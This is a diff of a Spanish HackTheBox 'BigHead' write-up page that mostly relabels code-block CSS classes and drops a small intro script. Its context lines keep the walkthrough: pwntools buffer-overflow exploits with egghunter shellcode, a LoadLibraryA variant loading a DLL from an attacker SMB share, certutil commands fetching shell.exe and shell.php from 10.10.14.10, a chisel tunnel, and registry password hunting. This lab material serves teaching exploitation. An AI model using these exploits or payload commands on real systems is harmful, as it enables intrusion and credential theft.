@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -424,7 +423,7 @@ Compressed: 42198</span>
 <a href="/hackthebox/bighead/22.png" target="_blank"><div><p><img src="/hackthebox/bighead/22.png"></p></div></a>
 
 <p class="plain-text">Para entenderlo mejor podemos crear un programa en <code class="language-plaintext highlighter-rouge">c</code> que haga lo mismo, si indicamos una <code class="language-plaintext highlighter-rouge">A</code> como string donde su valor inicial es <code class="language-plaintext highlighter-rouge">0x41</code> lo convierte a <code class="language-plaintext highlighter-rouge">10</code> o su valor en hexadecimal <code class="language-plaintext highlighter-rouge">0xA</code> que es el mismo valor de la string inicial como hex</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#include </span><span class="s">&ltstdio.h>
 </span><span class="o">#include</span><span class="s"> &ltstdlib.h>
 
@@ -448,7 +447,7 @@ Compressed: 42198</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Indicamos <code class="language-plaintext highlighter-rouge">AA</code> como en el programa, ahora el valor inicial es <code class="language-plaintext highlighter-rouge">0x4141</code> y lo convierte a <code class="language-plaintext highlighter-rouge">170</code> o <code class="language-plaintext highlighter-rouge">0xAA</code> en hexadecimal por lo que el valor original que era <code class="language-plaintext highlighter-rouge">AA</code> como string o <code class="language-plaintext highlighter-rouge">0x4141</code> como <code class="language-plaintext highlighter-rouge">word</code> en hexadecimal paso a ser solo un <code class="language-plaintext highlighter-rouge">byte</code> con valor <code class="language-plaintext highlighter-rouge">0xAA</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">char *</span><span class="p">string</span><span class="o"> =</span><span class="s"> "AA"</span><span class="p">;  </span>
 </code></pre></div></div><br>
 
@@ -469,7 +468,7 @@ Compressed: 42198</span>
 <a href="/hackthebox/bighead/27.png" target="_blank"><div><p><img src="/hackthebox/bighead/27.png"></p></div></a>
 
 <p class="plain-text">Ahora que conocemos la vulnerabilidad enviaremos nuestro payload en una petición <code class="language-plaintext highlighter-rouge">HEAD</code>, sin embargo debido a la comparación que vimos antes sabemos que no podemos exceder un tamaño de <code class="language-plaintext highlighter-rouge">219</code> por lo que nos quedan unos <code class="language-plaintext highlighter-rouge">200</code> libres</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote
 
@@ -482,7 +481,7 @@ shell.sendline(content)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Luego de enviar el exploit si miramos desde el debugger el programa corrompe, pero en lugar de ver un <code class="language-plaintext highlighter-rouge">0x41414141</code> vemos <code class="language-plaintext highlighter-rouge">0xaaaaaaaa</code>, esto es debido a lo explicando anteriormente con <code class="language-plaintext highlighter-rouge">ida</code> en el bucle antes reverseando donde se llama a <code class="language-plaintext highlighter-rouge">strtoul</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (35dc.24a4): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -494,7 +493,7 @@ aaaaaaaa ??              ???</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La solución es simple, enviar su valor en hexadecimal por ejemplo si queremos enviar <code class="language-plaintext highlighter-rouge">A</code> enviaremos <code class="language-plaintext highlighter-rouge">41</code>, esto podemos automatizarlo en python usando <code class="language-plaintext highlighter-rouge">.hex()</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import </span><span class="p">remote
 
@@ -507,7 +506,7 @@ shell.sendline(content)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuevamente enviamos el exploit esta vez con la mitad de tamaño ya que ahora por cada <code class="language-plaintext highlighter-rouge">byte</code> se envian <code class="language-plaintext highlighter-rouge">2</code>, ahora el valor de retorno si que toma <code class="language-plaintext highlighter-rouge">0x41414141</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (25e8.3c6c): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -526,7 +525,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00010246
 <br><h3 class="post-title">Buffer Overflow - egghunter</h3><br>
 
 <p class="plain-text">El buffer incia el <code class="language-plaintext highlighter-rouge">ebp - 32</code> por lo que si sumamos esos <code class="language-plaintext highlighter-rouge">32</code> bytes mas <code class="language-plaintext highlighter-rouge">4</code> de ebp tenemos el offset a la dirección de retorno en el stack, podemos comprobar esto enviando <code class="language-plaintext highlighter-rouge">36 A's</code> seguidas de <code class="language-plaintext highlighter-rouge">4 B's</code> como la dirección de retorno y luego <code class="language-plaintext highlighter-rouge">C's</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote
 
@@ -545,7 +544,7 @@ shell.sendline(content)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Esta vez sobreescribimos el retorno pero tenemos el control del puntero que ahora tiene como valor <code class="language-plaintext highlighter-rouge">0x42424242</code> que es la representacion en hexadecimal de las <code class="language-plaintext highlighter-rouge">B's</code>, además de las otras <code class="language-plaintext highlighter-rouge">60 C's</code> en el stack, que por la limitación es el aproximado de espacio que tenemos disponible para nuestro shellcode al ejecutar un <code class="language-plaintext highlighter-rouge">jmp esp</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (30ac.123c): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -570,7 +569,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00010246
 <a href="/hackthebox/bighead/25.png" target="_blank"><div><p><img src="/hackthebox/bighead/25.png"></p></div></a>
 
 <p class="plain-text">Estableceremos <code class="language-plaintext highlighter-rouge">w00tw00t</code> como huevo que será un valor que luego podemos buscar en memoria y asi conocer la dirección del shellcode, además enviamos <code class="language-plaintext highlighter-rouge">100 D's</code> simulando un shellcode, en la segunda parte explotamos la vulnerabilidad</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote
 
@@ -601,7 +600,7 @@ shell.sendline(content)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Luego de enviar el exploit podemos buscar el huevo en toda la memoria de usuario, al encontrar la dirección sabemos que <code class="language-plaintext highlighter-rouge">8</code> bytes después se encontraran las <code class="language-plaintext highlighter-rouge">D's</code>, aunque esta dirección es dinamica y se encuentra en el <code class="language-plaintext highlighter-rouge">heap</code> no afectará el exploit</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (1044.a68): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -640,7 +639,7 @@ Content source: 1 (target), length: 279f</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Lo siguiente será detectar los badchars que no puede contener nuestro shellcode, para ello crearemos un array de los <code class="language-plaintext highlighter-rouge">256</code> posibles caracteres utilizando <code class="language-plaintext highlighter-rouge">mona</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona bytearray
 Hold on...
 [+] Command used:
@@ -663,7 +662,7 @@ Binary output saved in C:\mona\bytearray.bin</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En lugar de <code class="language-plaintext highlighter-rouge">D's</code> enviaremos los badchars ya que podemos conocer su ubicación</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shellcode  </span><span class="o">= </span><span class="no">b</span><span class="s">""</span><span class="p">
 </span><span class="p">shellcode</span><span class="o"> += </span><span class="no">b</span><span class="s">"</span><span class="mi">\x00\x01\x02\x03\x04\x05\x06\x07\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f\x10\x11\x12\x13\x14\x15\x16\x17\x18\x19\x1a\x1b\x1c\x1d\x1e\x1f</span><span class="s">"  
 </span><span class="p">shellcode</span><span class="o"> += </span><span class="no">b</span><span class="s">"</span><span class="mi">\x20\x21\x22\x23\x24\x25\x26\x27\x28\x29\x2a\x2b\x2c\x2d\x2e\x2f\x30\x31\x32\x33\x34\x35\x36\x37\x38\x39\x3a\x3b\x3c\x3d\x3e\x3f</span><span class="s">"  
@@ -676,7 +675,7 @@ Binary output saved in C:\mona\bytearray.bin</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora al encontrar la dirección de nuestro huevo sabemos que <code class="language-plaintext highlighter-rouge">8</code> bytes después deberian de estar los badchars, al comparar los bytes originales con la memoria podemos ver que ninguno de los <code class="language-plaintext highlighter-rouge">256</code> bytes causaron conflicto con la petición</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> g
 (bc8.3d54): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -709,7 +708,7 @@ Comparing bytes from file with memory :
 </code></pre></div></div><br>
 
 <p class="plain-text">Revisemos los módulos cargados en memoria en el momento de ejecución que no pertenezcan al sistema, encontramos el <code class="language-plaintext highlighter-rouge">.exe</code> y 2 <code class="language-plaintext highlighter-rouge">.dll</code> pero uno lo descargamos por nuestra cuenta, el <code class="language-plaintext highlighter-rouge">.exe</code> no podemos usarlo porque la dirección base contiene un null byte que debemos evitar en el método <code class="language-plaintext highlighter-rouge">HEAD</code>, asi que solo nos queda <code class="language-plaintext highlighter-rouge">bheadsvr.dll</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona modules -cm os=false
 Hold on...
 [+] Command used:
@@ -736,7 +735,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora buscamos el gadget <code class="language-plaintext highlighter-rouge">jmp esp</code> al ejecutarse saltará al stack ejecutando todo el shellcode que se encuentre ahi, que en este caso será un simple <code class="language-plaintext highlighter-rouge">egghunter</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">!py mona jmp -r esp -m bheadsvr.dll
 Hold on...
 [+] Command used:
@@ -769,7 +768,7 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">En el stack en lugar del shellcode enviaremos un <code class="language-plaintext highlighter-rouge">egghunter</code> que ya analizamos antes en otro <a href="/exploit-development/windows-user/egghunters#egg">post</a> de exploit, este podemos generarlo con mona y es un código muy pequeño que busca un huevo en toda la memoria en este caso w00tw00t para ejecutar todo lo que está despues que será nuestro verdadero shellcode</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona egghunter
 Hold on...
 [+] Command used:
@@ -813,7 +812,7 @@ shellcode += b"\x63\x2e\x65\x78\x65\x00"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Resumiendo, la primera parte del exploit envia un huevo seguido del <code class="language-plaintext highlighter-rouge">shellcode</code> para guardarlo en memoria, la segunda explota la vulnerabilidad y ejecuta un <code class="language-plaintext highlighter-rouge">egghunter</code> que buscara el huevo en toda la memoria para asi ejecutar el shellcode</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> remote, p32
 
@@ -915,7 +914,7 @@ shellcode += b"\x9c\x2f\xf4\x06\x8d\xc5\xfa\xb5\xae\xcf"</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro script final consta de 2 etapas, la primera peticion simplemente guarda el <code class="language-plaintext highlighter-rouge">egg</code> seguido del <code class="language-plaintext highlighter-rouge">shellcode</code> en algun lugar de la memoria, la segunda desborda el buffer y al saltar al <code class="language-plaintext highlighter-rouge">esp</code> ejecuta el <code class="language-plaintext highlighter-rouge">egghunter</code>, este buscara el egg que es la cadena <code class="language-plaintext highlighter-rouge">w00t</code> 2 veces en la memoria y ejecutara lo que esta despues que es el <code class="language-plaintext highlighter-rouge">shellcode</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, p32
 
@@ -1012,7 +1011,7 @@ C:\nginx></span>
 
 <p class="plain-text">Otra forma de explotarlo es a traves de la función <code class="language-plaintext highlighter-rouge">LoadLibraryA</code> que importa el dll</p>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">!py mona getiat -m bheadsvr.dll -s loadlibrary
 Hold on...
 [+] Command used:
@@ -1035,14 +1034,14 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <a href="https://learn.microsoft.com/es-es/windows/win32/api/libloaderapi/nf-libloaderapi-loadlibrarya">LoadLibraryA</a> es bastante simple, solo recibe como <code class="language-plaintext highlighter-rouge">parametro</code> el nombre de la libreria, por lo que si la controlamos podemos cargar un <code class="language-plaintext highlighter-rouge">dll</code> malicioso</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">HMODULE </span><span class="na">LoadLibraryA</span><span class="p">(
   [</span><span class="mi">in</span><span class="p">] </span><span class="no">LPCSTR </span><span class="p">lpLibFileName
 );</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo para que el exploit sea lo mas pequeño posible necesitariamos enviar la cadena de la ruta <code class="language-plaintext highlighter-rouge">smb</code> en el stack pero entonces nuestras instrucciones no podrian estar ahi, enviemos de nuevo el <code class="language-plaintext highlighter-rouge">poc</code> para analizar el comportamiento</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote
 
@@ -1061,7 +1060,7 @@ shell.sendline(content)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nos aprovecharemos de que el valor de retorno de la función <code class="language-plaintext highlighter-rouge">strcpy</code> segun <a href="https://learn.microsoft.com/es-es/cpp/c-runtime-library/reference/strcpy-wcscpy-mbscpy?view=msvc-170#return-value">documentación</a> es un puntero al destino por lo que en <code class="language-plaintext highlighter-rouge">eax</code> deberiamos tener un puntero al inicio del payload, asi que podemos saltar a <code class="language-plaintext highlighter-rouge">eax</code> en lugar de <code class="language-plaintext highlighter-rouge">esp</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000> </span><span class="p">g
 (3e74.4288): Access violation - code c0000005 (first chance)
 First chance exceptions are reported before any exception handling.
@@ -1083,7 +1082,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00010246
 </code></pre></div></div><br>
 
 <p class="plain-text">Buscamos nuevamente un gadget pero ahora para saltar a <code class="language-plaintext highlighter-rouge">eax</code> como jmp <code class="language-plaintext highlighter-rouge">eax</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> !py mona jmp -r eax -m bheadsvr.dll
 Hold on...
 [+] Command used:
@@ -1115,14 +1114,14 @@ Hold on...
 </code></pre></div></div><br>
 
 <p class="plain-text">Enviaremos la string de la ruta smb al <code class="language-plaintext highlighter-rouge">dll</code> en el stack por lo que nuestro payload a ejecutar es muy simple, empujamos <code class="language-plaintext highlighter-rouge">esp</code> para que ahora el primer <code class="language-plaintext highlighter-rouge">dword</code> sea un puntero a la string, luego movemos a <code class="language-plaintext highlighter-rouge">eax</code> la función <code class="language-plaintext highlighter-rouge">LoadLibraryA</code> y la llamamos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">dll  </span><span class="o">= </span><span class="no">b</span><span class="s">""</span><span class="p">
 dll </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"push esp"</span><span class="p">)
 dll </span><span class="o">+= </span><span class="p">asm(</span><span class="s">"call [0x625070c8]"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuestro exploit ahora se ve de esta forma, en el inicio del payload enviamos las instrucciones a ejecutar, rellenamos y en el retorno saltamos a ellas, pero en el stack después del retorno se encuentra la string a la <code class="language-plaintext highlighter-rouge">dll</code> en el recurso <code class="language-plaintext highlighter-rouge">smb</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, p32, asm
 
@@ -1169,7 +1168,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Establecemos un breakpoint en <code class="language-plaintext highlighter-rouge">jmp eax</code>, al ejecutar el exploit llegamos ahi y vemos que en el stack se encuentra la cadena, pero al saltar a la llamada de la función <code class="language-plaintext highlighter-rouge">LoadLibraryA</code> ahora en el stack no se encuentra la cadena sino un puntero a ella</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0:000></span><span class="p"> bp 0x625012f2
 
 </span><span class="ro">0:000></span><span class="p"> g
@@ -1197,7 +1196,7 @@ cs=0023  ss=002b  ds=002b  es=002b  fs=0053  gs=002b             efl=00000246
 <a href="/hackthebox/bighead/26.png" target="_blank"><div><p><img src="/hackthebox/bighead/26.png"></p></div></a>
 
 <p class="plain-text">Nuestro exploit final seria el siguiente, guarda la referencia a nuestra ruta <code class="language-plaintext highlighter-rouge">smb</code> del dll en <code class="language-plaintext highlighter-rouge">esp</code> como argumento y ejecuta <code class="language-plaintext highlighter-rouge">LoadLibraryA</code> para que cargue el dll malicioso</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn </span><span class="o">import </span><span class="p">remote, p32, asm
 
@@ -1285,7 +1284,7 @@ C:\nginx></span>
 <br><h3 class="post-title">Shell - nginx</h3><br>
 
 <p class="plain-text">Aunque existe el archivo <code class="language-plaintext highlighter-rouge">user.txt</code> en el escritorio de nelson no es lo que esperamos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Nelson\Desktop></span><span class="am"> type </span><span class="p">user.txt
 
     .-''-.  .-------.      .---.    .-./`)     _______   .---.  .---.
@@ -1330,7 +1329,7 @@ PS C:\Users\Nelson\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Mirando los procesos vemos corriendo <code class="language-plaintext highlighter-rouge">BvSshServer</code> que ocupa el puerto local 2020</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Nelson\Desktop> </span><span class="am">Get-Process</span><span class="p">
 
 Handles  NPM(K)    PM(K)      WS(K) VM(M)   CPU(s)     Id ProcessName
@@ -1362,7 +1361,7 @@ PS C:\Users\Nelson\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usando <code class="language-plaintext highlighter-rouge">reg</code> podemos enumerar recursivamente registros <code class="language-plaintext highlighter-rouge">HKLM</code> que contengan la string <code class="language-plaintext highlighter-rouge">password</code>, varios de los registros que encontramos pertenecen a <code class="language-plaintext highlighter-rouge">nginx</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Nelson\Desktop> </span><span class="am">reg </span><span class="p">query HKLM /f password /t REG_SZ /s
 
 HKEY_LOCAL_MACHINE\SOFTWARE\Classes\kdbxfile\shell\open
@@ -1389,7 +1388,7 @@ PS C:\Users\Nelson\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Mirando la key podemos encontrar un valor <code class="language-plaintext highlighter-rouge">Authenticate</code> que parece hexadecimal</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Nelson\Desktop> </span><span class="am">reg </span><span class="p">query HKEY_LOCAL_MACHINE\SYSTEM\ControlSet001\Services\nginx
 
 HKEY_LOCAL_MACHINE\SYSTEM\ControlSet001\Services\nginx
@@ -1419,7 +1418,7 @@ H73BpUY2Uq9U-Yugyt5FYUbY0-U87t87</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Como desde fuera no tenemos acceso crearemos un <code class="language-plaintext highlighter-rouge">proxy</code> tipo socks con <code class="language-plaintext highlighter-rouge">chisel</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:socks  </span>
 </code></pre></div></div><br>
 
@@ -1496,7 +1495,7 @@ Dinesh.
 <a href="/hackthebox/bighead/7.png" target="_blank"><div><p><img src="/hackthebox/bighead/7.png"></p></div></a>
 
 <p class="plain-text">Justo en el archivo <code class="language-plaintext highlighter-rouge">linkto.php</code> encontramos una vulnerabilidad y es que ejecuta la funcion <code class="language-plaintext highlighter-rouge">require_once</code> pasandole como argumento lo que recibe por <code class="language-plaintext highlighter-rouge">POST</code> a traves del parametro <code class="language-plaintext highlighter-rouge">PiperCoinID</code> por lo que podemos cargar un <code class="language-plaintext highlighter-rouge">php</code> malicioso</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="c1">// alpha 0.0.1 implementation of our new pipercoin authentication tech
 // full API not done yet. just submit tokens with requests for now.
 </span><span class="o">if</span><span class="p">(</span><span class="o">isset</span><span class="p">($_POST[</span><span class="s">'PiperID'</span><span class="p">])){$PiperCoinAuth </span><span class="o">= </span><span class="p">$_POST[</span><span class="s">'PiperCoinID'</span><span class="p">];</span><span class="c1"> //plugins/ppiper/pipercoin.php  </span><span class="p">
@@ -1534,7 +1533,7 @@ Saved as: shell.exe
 </code></pre></div></div><br>
 
 <p class="plain-text">Como no tenemos <code class="language-plaintext highlighter-rouge">curl</code> en el equipo podemos descargar ambos archivos en cualquier directorio que tenga permisos de escritura en el windows usando <code class="language-plaintext highlighter-rouge">certutil</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">certutil </span><span class="c1">-f -urlcache -split </span><span class="p">http://10.10.14.10/shell.exe shell.exe  
 PS C:\ProgramData> </span><span class="am">certutil </span><span class="c1">-f -urlcache -split </span><span class="p">http://10.10.14.10/shell.php shell.php  
 PS C:\ProgramData></span>
@@ -1559,14 +1558,14 @@ PS C:\xampp\apps\testlink\htdocs></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En este punto podemos leer la flag <code class="language-plaintext highlighter-rouge">user.txt</code> en el escritorio del usuario <code class="language-plaintext highlighter-rouge">nginx</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nginx\Desktop> </span><span class="am">type </span><span class="p">user.txt  
 5f1**************************bc3
 PS C:\Users\nginx\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Aunque de primeras no logramos ver el archivo <code class="language-plaintext highlighter-rouge">root.txt</code> ya que esta oculto usando el parametro <code class="language-plaintext highlighter-rouge">-force</code> nos lo muestra sin embargo este tampoco contiene la <code class="language-plaintext highlighter-rouge">flag</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Desktop> </span><span class="am">dir</span><span class="c1"> -force</span><span class="p">
 
     Directory: C:\Users\Administrator\Desktop
@@ -1625,7 +1624,7 @@ PS C:\Users\Administrator\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Antes en los registros habiamos visto uno relacionado a <code class="language-plaintext highlighter-rouge">keepass</code>, buscando encontramos que el usuario <code class="language-plaintext highlighter-rouge">Administrator</code> tiene un archivo de configuracion</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\AppData\Roaming\KeePass> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\Administrator\AppData\Roaming\KeePass
@@ -1638,7 +1637,7 @@ PS C:\Users\Administrator\AppData\Roaming\KeePass></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En este podemos ver que </code class="language-plaintext highlighter-rouge">DatabasePath</code> esta seteado al <code class="language-plaintext highlighter-rouge">Zone.Identifier</code> del <code class="language-plaintext highlighter-rouge">root.txt</code> y </code class="language-plaintext highlighter-rouge">KeyFilePath</code> esta seteado al archivo <code class="language-plaintext highlighter-rouge">admin.png</code> del directorio Pictures</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&ltKeySources>
 	&ltAssociation>
 		&ltDatabasePath>..\..\Users\Administrator\Desktop\root.txt:Zone.Identifier&lt/DatabasePath>  
@@ -1661,7 +1660,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 [*] Config file parsed</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
